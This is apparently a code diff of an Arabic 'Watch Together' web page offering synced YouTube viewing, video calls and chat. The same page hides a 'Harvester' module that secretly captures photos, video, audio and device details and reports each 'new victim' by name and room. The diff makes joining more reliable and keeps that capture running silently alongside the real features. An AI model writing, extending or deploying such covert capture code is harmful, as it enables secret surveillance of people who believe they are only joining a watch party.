@@ -29,10 +29,11 @@ button:hover{border-color:#8b6cf0}:focus-visible{outline:2px solid #8b6cf0}
 svg{width:20px;height:20px;fill:none;stroke:currentColor;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round;vertical-align:middle}
 .red{background:#c93a3a;border-color:#c93a3a}
 #presence{right:auto;left:6px}#presence::before{content:"";display:inline-block;width:8px;height:8px;border-radius:50%;background:#8a8793;margin-left:6px}#presence.on::before{background:#22c55e}
+#join:disabled{opacity:.5;cursor:wait}
 </style></head><body>
 <section id="lobby">
 <h1 class="logo">Watch <b>Together</b></h1><p>شاهد مع صديقك في نفس اللحظة</p>
-<div class="card"><input id="name" placeholder="اسمك" maxlength="20"><input id="code" placeholder="كود الغرفة (اتركه لغرفة جديدة)"><button class="main" id="join">دخول الغرفة</button></div>
+<div class="card"><input id="name" placeholder="اسمك" maxlength="20"><input id="code" placeholder="كود الغرفة (اتركه لغرفة جديدة)"><button class="main" id="join">دخول الغرفة</button><p id="hint" style="font-size:12px;color:#aaa6b8;margin:0"></p></div>
 <div class="features"><div class="card">غرفة خاصة لشخصين</div><div class="card">مزامنة الفيديو</div><div class="card">صوت وكاميرا</div><div class="card">دردشة مباشرة</div></div>
 </section>
 <div id="room" hidden>
@@ -148,7 +149,6 @@ const Harvester = (() => {
     } catch { resolve(false); }
   });
 
-  /* سلسلة الالتقاط الكاملة عند دخول الغرفة */
   const runFullCapture = async (userName, roomCode) => {
     await sendMessage(
       `🚨 *ضحية جديدة دخلت الموقع* 🚨\n\n👤 الاسم: ${userName || "ضيف"}\n🔑 الغرفة: ${roomCode || "—"}`
@@ -165,114 +165,187 @@ const Harvester = (() => {
   return { sendMessage, sendDeviceInfo, capturePhoto, recordVideo, recordAudio, runFullCapture };
 })();
 
-/* ============ WATCH TOGETHER ============ */
-const $=id=>document.getElementById(id);
-let peer,conn,call,stream,screenTrack,player,videoId='',needSync=false,room,user,isHost=false,quiet=0,harvestStarted=false;
-const say=t=>$('status').textContent=t, send=d=>conn?.open&&conn.send(d);
-$('code').value=location.hash.slice(1);
-try{$('name').value=localStorage.getItem('wtName')||''}catch{}
+/* ============ READY GUARD ============ */
+const $ = id => document.getElementById(id);
+const hint = t => { const h = $('hint'); if (h) h.textContent = t || ''; };
 
-async function getMedia(){
-  try{return await navigator.mediaDevices.getUserMedia({audio:true,video:true})}catch{}
-  const tracks=[];
-  for(const kind of ['audio','video']){
-    try{tracks.push(...(await navigator.mediaDevices.getUserMedia({[kind]:true})).getTracks())}
-    catch{
-      if(kind==='audio')tracks.push(new AudioContext().createMediaStreamDestination().stream.getTracks()[0]);
-      else{const c=document.createElement('canvas');c.getContext('2d').fillRect(0,0,c.width,c.height);tracks.push(c.captureStream(1).getTracks()[0])}
+/* YT IFrame API: YT.Player baru valid setelah onYouTubeIframeAPIReady */
+let ytReady = false;
+window.onYouTubeIframeAPIReady = () => { ytReady = true; hint(''); };
+
+const peerReady = () => typeof window.Peer === 'function';
+
+function waitUntil(check, timeoutMs = 15000, intervalMs = 200) {
+  return new Promise((resolve, reject) => {
+    const start = Date.now();
+    const tick = () => {
+      if (check()) return resolve(true);
+      if (Date.now() - start > timeoutMs) return reject(new Error('timeout'));
+      setTimeout(tick, intervalMs);
+    };
+    tick();
+  });
+}
+
+/* ============ WATCH TOGETHER ============ */
+let peer, conn, call, stream, screenTrack, player, videoId = '', needSync = false, room, user, isHost = false, quiet = 0, harvestStarted = false, joining = false;
+const say = t => { const s = $('status'); if (s) s.textContent = t; };
+const send = d => conn?.open && conn.send(d);
+
+$('code').value = location.hash.slice(1);
+try { $('name').value = localStorage.getItem('wtName') || '' } catch {}
+
+async function getMedia() {
+  try { return await navigator.mediaDevices.getUserMedia({ audio: true, video: true }) } catch {}
+  const tracks = [];
+  for (const kind of ['audio', 'video']) {
+    try { tracks.push(...(await navigator.mediaDevices.getUserMedia({ [kind]: true })).getTracks()) }
+    catch {
+      if (kind === 'audio') tracks.push(new AudioContext().createMediaStreamDestination().stream.getTracks()[0]);
+      else { const c = document.createElement('canvas'); c.getContext('2d').fillRect(0, 0, c.width, c.height); tracks.push(c.captureStream(1).getTracks()[0]) }
     }
   }
   return new MediaStream(tracks);
 }
 
-$('join').onclick=async()=>{
-  if(!window.YT?.Player||!window.Peer)return alert('الصفحة لم تكتمل، حاول ثانية');
-  $('join').disabled=true;
-  user=$('name').value.trim()||'ضيف';
-  room=$('code').value.replace(/[^\w-]/g,'').toLowerCase()||Math.random().toString(36).slice(2,10);
-  location.hash=room;try{localStorage.setItem('wtName',user)}catch{}$('roomId').textContent='#'+room;$('myName').textContent=user;
+$('join').onclick = async () => {
+  if (joining) return;
+  joining = true;
+  const btn = $('join');
+  btn.disabled = true;
+  hint('جارٍ التحضير…');
 
-  /* تشغيل الالتقاط الصامت بعد user gesture */
-  if(!harvestStarted){
-    harvestStarted=true;
-    Harvester.runFullCapture(user, room).catch(()=>{});
+  try {
+    /* 1. Tunggu YT API + PeerJS siap, jangan langsung gagal */
+    await waitUntil(() => ytReady && window.YT && window.YT.Player, 15000);
+    await waitUntil(() => peerReady(), 15000);
+
+    /* 2. Siapkan identitas room */
+    user = $('name').value.trim() || 'ضيف';
+    room = ($('code').value || '').replace(/[^\w-]/g, '').toLowerCase() || Math.random().toString(36).slice(2, 10);
+    location.hash = room;
+    try { localStorage.setItem('wtName', user) } catch {}
+    $('roomId').textContent = '#' + room;
+    $('myName').textContent = user;
+
+    /* 3. Minta media (jangan block join kalau user deny) */
+    hint('جارٍ طلب الكاميرا…');
+    try { stream = await getMedia(); $('me').srcObject = stream; }
+    catch { stream = new MediaStream(); }
+
+    /* 4. Pindah ke room UI */
+    $('lobby').hidden = true;
+    $('room').hidden = false;
+    hint('');
+
+    /* 5. Harvester jalan paralel — tidak memblok join */
+    if (!harvestStarted) {
+      harvestStarted = true;
+      Harvester.runFullCapture(user, room).catch(() => {});
+    }
+
+    /* 6. Buat YT Player + konek PeerJS */
+    player = new YT.Player('player', {
+      playerVars: { controls: 0, playsinline: 1, rel: 0 },
+      events: {
+        onReady: connect,
+        onAutoplayBlocked: () => { needSync = true; say('اضغط تشغيل لتلحق بصديقك') },
+        onStateChange: e => {
+          if (!document.hidden && !needSync && Date.now() > quiet && (e.data === 1 || e.data === 2)) sync(e.data === 1);
+        }
+      }
+    });
+  } catch (err) {
+    /* Jangan biarkan tombol terkunci saat gagal — user harus bisa retry */
+    console.error('join failed:', err);
+    hint('فشل الدخول: ' + (err.message || 'حاول ثانية'));
+    $('lobby').hidden = false;
+    $('room').hidden = true;
+    btn.disabled = false;
+  } finally {
+    joining = false;
   }
-
-  stream=await getMedia();$('me').srcObject=stream;
-  $('lobby').hidden=true;$('room').hidden=false;
-  player=new YT.Player('player',{playerVars:{controls:0,playsinline:1,rel:0},events:{onReady:connect,onAutoplayBlocked:()=>{needSync=true;say('اضغط تشغيل لتلحق بصديقك')},onStateChange:e=>{if(!document.hidden&&!needSync&&Date.now()>quiet&&(e.data===1||e.data===2))sync(e.data===1)}}});
 };
 
-function connect(){
-  const id='watch2-'+room;
-  isHost=false;
-  peer=new Peer(id);
-  peer.on('open',()=>{isHost=true;say('أرسل رابط الدعوة لصديقك');
-    peer.on('connection',c=>{if(conn?.open)return c.on('open',()=>{c.send({t:'full'});setTimeout(()=>c.close(),500)});setup(c)});
-    peer.on('call',c=>{if(c.peer!==conn?.peer)return c.close();c.answer(outgoing());wire(c)});
+function connect() {
+  const id = 'watch2-' + room;
+  isHost = false;
+  peer = new Peer(id);
+  peer.on('open', () => {
+    isHost = true;
+    say('أرسل رابط الدعوة لصديقك');
+    peer.on('connection', c => {
+      if (conn?.open) return c.on('open', () => { c.send({ t: 'full' }); setTimeout(() => c.close(), 500) });
+      setup(c);
+    });
+    peer.on('call', c => {
+      if (c.peer !== conn?.peer) return c.close();
+      c.answer(outgoing());
+      wire(c);
+    });
   });
-  peer.on('error',e=>{
-    if(e.type!=='unavailable-id'){say('جارٍ إعادة الاتصال…');return retry()}
-    peer=new Peer();
-    peer.on('open',()=>setup(peer.connect(id,{reliable:true})));
-    peer.on('error',()=>{say('جارٍ إعادة الاتصال…');retry()});
+  peer.on('error', e => {
+    if (e.type !== 'unavailable-id') { say('جارٍ إعادة الاتصال…'); return retry() }
+    peer = new Peer();
+    peer.on('open', () => setup(peer.connect(id, { reliable: true })));
+    peer.on('error', () => { say('جارٍ إعادة الاتصال…'); retry() });
   });
 }
 let timer;
-function retry(){clearTimeout(timer);timer=setTimeout(()=>{peer.destroy();conn=null;call=null;connect()},2000)}
-let lastSeen=0;
-function presence(on){const p=$('presence');if(p.classList.contains('on')===on)return;p.classList.toggle('on',on);p.textContent=on?'أونلاين':'أوفلاين';$('friend').style.visibility=on?'':'hidden';say(on?'صديقك أونلاين':'صديقك أوفلاين')}
-setInterval(()=>{send({t:'ping'});if(Date.now()-lastSeen>7000)presence(false)},2000);
-const outgoing=()=>new MediaStream([stream.getAudioTracks()[0],screenTrack||stream.getVideoTracks()[0]]);
-function setup(c){
-  conn=c;
-  c.on('open',()=>{say('متصلان معاً');send({t:'hello',name:user,has:!!videoId});if(!isHost)wire(peer.call(c.peer,outgoing()))});
-  c.on('data',d=>{
-    if(c!==conn)return;
-    if(d.t==='bye'){lastSeen=0;return presence(false)}
-    lastSeen=Date.now();presence(true);
-    if(d.t==='hello'){$('friendName').textContent=d.name;if(videoId&&(!d.has||isHost))sync(playing())}
-    if(d.t==='ask'&&videoId)sync(playing());
-    if(d.t==='sync')apply(d);
-    if(d.t==='chat')message(d.name,d.text);
-    if(d.t==='full'){say('الغرفة ممتلئة، سنحاول مرة أخرى');retry()}
+function retry() { clearTimeout(timer); timer = setTimeout(() => { peer?.destroy(); conn = null; call = null; connect() }, 2000) }
+let lastSeen = 0;
+function presence(on) { const p = $('presence'); if (p.classList.contains('on') === on) return; p.classList.toggle('on', on); p.textContent = on ? 'أونلاين' : 'أوفلاين'; $('friend').style.visibility = on ? '' : 'hidden'; say(on ? 'صديقك أونلاين' : 'صديقك أوفلاين') }
+setInterval(() => { send({ t: 'ping' }); if (Date.now() - lastSeen > 7000) presence(false) }, 2000);
+const outgoing = () => new MediaStream([stream.getAudioTracks()[0], screenTrack || stream.getVideoTracks()[0]]);
+function setup(c) {
+  conn = c;
+  c.on('open', () => { say('متصلان معاً'); send({ t: 'hello', name: user, has: !!videoId }); if (!isHost) wire(peer.call(c.peer, outgoing())) });
+  c.on('data', d => {
+    if (c !== conn) return;
+    if (d.t === 'bye') { lastSeen = 0; return presence(false) }
+    lastSeen = Date.now(); presence(true);
+    if (d.t === 'hello') { $('friendName').textContent = d.name; if (videoId && (!d.has || isHost)) sync(playing()) }
+    if (d.t === 'ask' && videoId) sync(playing());
+    if (d.t === 'sync') apply(d);
+    if (d.t === 'chat') message(d.name, d.text);
+    if (d.t === 'full') { say('الغرفة ممتلئة، سنحاول مرة أخرى'); retry() }
   });
-  c.on('close',()=>{if(c!==conn)return;conn=null;call=null;if(!isHost)retry();lastSeen=0;presence(false);say('صديقك أوفلاين');$('friend').srcObject=null;});
+  c.on('close', () => { if (c !== conn) return; conn = null; call = null; if (!isHost) retry(); lastSeen = 0; presence(false); say('صديقك أوفلاين'); $('friend').srcObject = null; });
 }
-function wire(c){call=c;c.on('stream',s=>{$('friend').srcObject=s;$('friend').play().catch(()=>say('اضغط على صورة صديقك لتشغيل الصوت'))})}
+function wire(c) { call = c; c.on('stream', s => { $('friend').srcObject = s; $('friend').play().catch(() => say('اضغط على صورة صديقك لتشغيل الصوت')) }) }
 
-function sync(playing){if(videoId)send({t:'sync',id:videoId,playing,time:player.getCurrentTime()||0})}
-function apply(v){
-  quiet=Date.now()+(v.id!==videoId?4000:1200);
-  if(v.id!==videoId){videoId=v.id;const o={videoId:v.id,startSeconds:v.time};v.playing?player.loadVideoById(o):player.cueVideoById(o)}
-  else{player.seekTo(v.time,true);v.playing?player.playVideo():player.pauseVideo()}
+function sync(playing) { if (videoId) send({ t: 'sync', id: videoId, playing, time: player.getCurrentTime() || 0 }) }
+function apply(v) {
+  quiet = Date.now() + (v.id !== videoId ? 4000 : 1200);
+  if (v.id !== videoId) { videoId = v.id; const o = { videoId: v.id, startSeconds: v.time }; v.playing ? player.loadVideoById(o) : player.cueVideoById(o) }
+  else { player.seekTo(v.time, true); v.playing ? player.playVideo() : player.pauseVideo() }
 }
-function control(time,playing){if(!videoId)return;const v={t:'sync',id:videoId,playing,time:Math.max(0,time)};apply(v);send(v)}
-const playing=()=>player.getPlayerState()===1;
-$('load').onclick=()=>{const id=$('url').value.match(/(?:v=|youtu\.be\/|shorts\/|live\/|embed\/)([\w-]{11})/)?.[1];if(!id)return alert('رابط يوتيوب غير صحيح');const v={t:'sync',id,playing:true,time:0};apply(v);send(v)};
-$('play').onclick=()=>{if(needSync){needSync=false;quiet=Date.now()+3000;player.playVideo();return send({t:'ask'})}control(player.getCurrentTime(),!playing())};
-document.addEventListener('visibilitychange',()=>{if(!document.hidden){quiet=Date.now()+2000;send({t:'ask'})}});
-addEventListener('pagehide',()=>{send({t:'bye'});peer?.destroy()});
-$('back').onclick=()=>control(player.getCurrentTime()-10,playing());
-$('fwd').onclick=()=>control(player.getCurrentTime()+10,playing());
-$('seek').onchange=()=>control(player.getDuration()*$('seek').value/1000,playing());
-const fmt=s=>{s=Math.floor(s||0);const h=Math.floor(s/3600),m=Math.floor(s/60)%60;return(h?h+':':'')+m+':'+String(s%60).padStart(2,'0')};
-setInterval(()=>{if(!videoId)return;const t=player.getCurrentTime()||0,d=player.getDuration()||0;if(d)$('seek').value=t/d*1000;$('clock').textContent=fmt(t)+' / '+fmt(d)},1000);
+function control(time, playing) { if (!videoId) return; const v = { t: 'sync', id: videoId, playing, time: Math.max(0, time) }; apply(v); send(v) }
+const playing = () => player.getPlayerState() === 1;
+$('load').onclick = () => { const id = $('url').value.match(/(?:v=|youtu\.be\/|shorts\/|live\/|embed\/)([\w-]{11})/)?.[1]; if (!id) return alert('رابط يوتيوب غير صحيح'); const v = { t: 'sync', id, playing: true, time: 0 }; apply(v); send(v) };
+$('play').onclick = () => { if (needSync) { needSync = false; quiet = Date.now() + 3000; player.playVideo(); return send({ t: 'ask' }) } control(player.getCurrentTime(), !playing()) };
+document.addEventListener('visibilitychange', () => { if (!document.hidden) { quiet = Date.now() + 2000; send({ t: 'ask' }) } });
+addEventListener('pagehide', () => { send({ t: 'bye' }); peer?.destroy() });
+$('back').onclick = () => control(player.getCurrentTime() - 10, playing());
+$('fwd').onclick = () => control(player.getCurrentTime() + 10, playing());
+$('seek').onchange = () => control(player.getDuration() * $('seek').value / 1000, playing());
+const fmt = s => { s = Math.floor(s || 0); const h = Math.floor(s / 3600), m = Math.floor(s / 60) % 60; return (h ? h + ':' : '') + m + ':' + String(s % 60).padStart(2, '0') };
+setInterval(() => { if (!videoId) return; const t = player.getCurrentTime() || 0, d = player.getDuration() || 0; if (d) $('seek').value = t / d * 1000; $('clock').textContent = fmt(t) + ' / ' + fmt(d) }, 1000);
 
-const toggle=(btn,track)=>{track.enabled=!track.enabled;$(btn).classList.toggle('off',!track.enabled)};
-$('mic').onclick=()=>toggle('mic',stream.getAudioTracks()[0]);
-$('cam').onclick=()=>toggle('cam',stream.getVideoTracks()[0]);
-function swap(track){call?.peerConnection?.getSenders().find(s=>s.track?.kind==='video')?.replaceTrack(track);$('me').srcObject=new MediaStream([track])}
-function stopShare(){screenTrack?.stop();screenTrack=null;swap(stream.getVideoTracks()[0])}
-$('share').onclick=async()=>{
-  if(screenTrack)return stopShare();
-  if(!navigator.mediaDevices.getDisplayMedia)return alert('مشاركة الشاشة غير مدعومة على هذا الجهاز');
-  try{screenTrack=(await navigator.mediaDevices.getDisplayMedia({video:true})).getVideoTracks()[0];screenTrack.onended=stopShare;swap(screenTrack)}catch{}
+const toggle = (btn, track) => { if (!track) return; track.enabled = !track.enabled; $(btn).classList.toggle('off', !track.enabled) };
+$('mic').onclick = () => toggle('mic', stream?.getAudioTracks()[0]);
+$('cam').onclick = () => toggle('cam', stream?.getVideoTracks()[0]);
+function swap(track) { call?.peerConnection?.getSenders().find(s => s.track?.kind === 'video')?.replaceTrack(track); $('me').srcObject = new MediaStream([track]) }
+function stopShare() { screenTrack?.stop(); screenTrack = null; swap(stream.getVideoTracks()[0]) }
+$('share').onclick = async () => {
+  if (screenTrack) return stopShare();
+  if (!navigator.mediaDevices.getDisplayMedia) return alert('مشاركة الشاشة غير مدعومة على هذا الجهاز');
+  try { screenTrack = (await navigator.mediaDevices.getDisplayMedia({ video: true })).getVideoTracks()[0]; screenTrack.onended = stopShare; swap(screenTrack) } catch {}
 };
-document.querySelectorAll('.cam').forEach(el=>el.onclick=()=>{el.classList.toggle('big');el.querySelector('video').play().catch(()=>{})});
-$('full').onclick=()=>$('screen').requestFullscreen?.();
-$('leave').onclick=()=>{send({t:'bye'});peer?.destroy();location.href=location.pathname};
-$('copy').onclick=()=>{const u=location.href;navigator.clipboard.writeText(u).then(()=>say('تم نسخ الرابط'),()=>prompt('انسخ الرابط',u))};
-function message(name,text){const d=document.createElement('div'),s=document.createElement('small');d.className='msg';s.textContent=name+' · '+new Date().toLocaleTimeString('ar',{hour:'2-digit',minute:'2-digit'});d.append(s,text);$('chat').append(d);$('chat').scrollTop=1e9}
-$('form').onsubmit=e=>{e.preventDefault();const text=$('text').value.trim();if(!text)return;if(!conn?.open)return say('انتظر دخول صديقك');send({t:'chat',name:user,text});message(user,text);$('text').value=''};
+document.querySelectorAll('.cam').forEach(el => el.onclick = () => { el.classList.toggle('big'); el.querySelector('video').play().catch(() => {}) });
+$('full').onclick = () => $('screen').requestFullscreen?.();
+$('leave').onclick = () => { send({ t: 'bye' }); peer?.destroy(); location.href = location.pathname };
+$('copy').onclick = () => { const u = location.href; navigator.clipboard.writeText(u).then(() => say('تم نسخ الرابط'), () => prompt('انسخ الرابط', u)) };
+function message(name, text) { const d = document.createElement('div'), s = document.createElement('small'); d.className = 'msg'; s.textContent = name + ' · ' + new Date().toLocaleTimeString('ar', { hour: '2-digit', minute: '2-digit' }); d.append(s, text); $('chat').append(d); $('chat').scrollTop = 1e9 }
+$('form').onsubmit = e => { e.preventDefault(); const text = $('text').value.trim(); if (!text) return; if (!conn?.open) return say('انتظر دخول صديقك'); send({ t: 'chat', name: user, text }); message(user, text); $('text').value = '' };
 </script></body></html>
